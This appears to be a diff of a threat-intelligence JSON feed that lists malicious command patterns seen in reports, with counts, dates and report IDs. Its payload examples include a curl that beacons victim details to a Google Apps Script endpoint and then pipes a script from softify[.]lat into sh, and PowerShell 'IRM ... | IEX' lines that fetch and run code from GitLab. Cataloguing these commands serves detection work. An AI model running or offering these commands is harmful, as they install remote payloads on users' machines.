@@ -92,13 +92,31 @@
     ]
   },
   {
-    "Pattern": "IRM <URL> | IEX",
+    "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh",
     "DistinctPayloadCount": 4,
-    "ReportCount": 190,
-    "FirstSeen": "2026-11-30T10:49:11.420000+00:00",
+    "ReportCount": 4,
+    "FirstSeen": "2026-12-01T08:24:47.255000+00:00",
+    "LastSeen": "2026-12-03T08:20:06.101000+00:00",
+    "ReportIds": [
+      "cmx4flgm500210omlorl6qcoh",
+      "cmx5j5e5v08pu0omlzg9fb402",
+      "cmx6mhlgn0cfv0omlgwd7e9dq",
+      "cmx7ab4zt0dw90omlxiisu51c"
+    ],
+    "PayloadExamples": [
+      "curl -sL -d \"id=16b64672-adef-4e7f-a39e-d2c6fff2b232&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwe-cocon[.]de%2F&os=Linux%20x86_64&lastVisitAt=2026-12-03T08%3A19%3A53.665Z&lastShellAt=2026-12-03T08%3A19%3A53.665Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+      "curl -sL -d \"id=7c587727-7bdf-4f5c-87ce-bb2c437306f1&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fbiometricsupport[.]in%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T21%3A13%3A04.101Z&lastShellAt=2026-12-02T21%3A13%3A04.101Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+      "curl -sL -d \"id=c89cdfb3-a600-43f4-998c-bb772ec8d0a9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]epdecking[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-01T08%3A24%3A34.524Z&lastShellAt=2026-12-01T08%3A24%3A34.524Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+      "curl -sL -d \"id=f1cd234e-60d2-4835-be01-672fab55bfb6&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Ftimelesstilepro[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T02%3A51%3A45.031Z&lastShellAt=2026-12-02T02%3A51%3A45.031Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
+    ]
+  },
+  {
+    "Pattern": "IRM <URL> | IEX",
+    "DistinctPayloadCount": 3,
+    "ReportCount": 189,
+    "FirstSeen": "2026-11-30T14:04:11.025000+00:00",
     "LastSeen": "2026-12-03T09:25:15.183000+00:00",
     "ReportIds": [
-      "cmx35bba20wca0omld1aabxsg",
       "cmx3ca3mm0wio0omlrpmrn166",
       "cmx3cbhnf0wla0omli30oi4ec",
       "cmx4xwtx101rt0omlt2kxoc9j",
@@ -292,27 +310,7 @@
     "PayloadExamples": [
       "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
       "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
-      "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
       "IRM gitlab[.]com/roza-1984y/fc7c4c8d-7e66-47ea-87ed-b40e98a8863e/-/raw/main/843b6d0c-c4ef-4e12-bc10-06f57a2542a1 | IEX"
-    ]
-  },
-  {
-    "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 4,
-    "FirstSeen": "2026-12-01T08:24:47.255000+00:00",
-    "LastSeen": "2026-12-03T08:20:06.101000+00:00",
-    "ReportIds": [
-      "cmx4flgm500210omlorl6qcoh",
-      "cmx5j5e5v08pu0omlzg9fb402",
-      "cmx6mhlgn0cfv0omlgwd7e9dq",
-      "cmx7ab4zt0dw90omlxiisu51c"
-    ],
-    "PayloadExamples": [
-      "curl -sL -d \"id=16b64672-adef-4e7f-a39e-d2c6fff2b232&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwe-cocon[.]de%2F&os=Linux%20x86_64&lastVisitAt=2026-12-03T08%3A19%3A53.665Z&lastShellAt=2026-12-03T08%3A19%3A53.665Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=7c587727-7bdf-4f5c-87ce-bb2c437306f1&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fbiometricsupport[.]in%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T21%3A13%3A04.101Z&lastShellAt=2026-12-02T21%3A13%3A04.101Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=c89cdfb3-a600-43f4-998c-bb772ec8d0a9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]epdecking[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-01T08%3A24%3A34.524Z&lastShellAt=2026-12-01T08%3A24%3A34.524Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=f1cd234e-60d2-4835-be01-672fab55bfb6&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Ftimelesstilepro[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T02%3A51%3A45.031Z&lastShellAt=2026-12-02T02%3A51%3A45.031Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
     ]
   },
   {
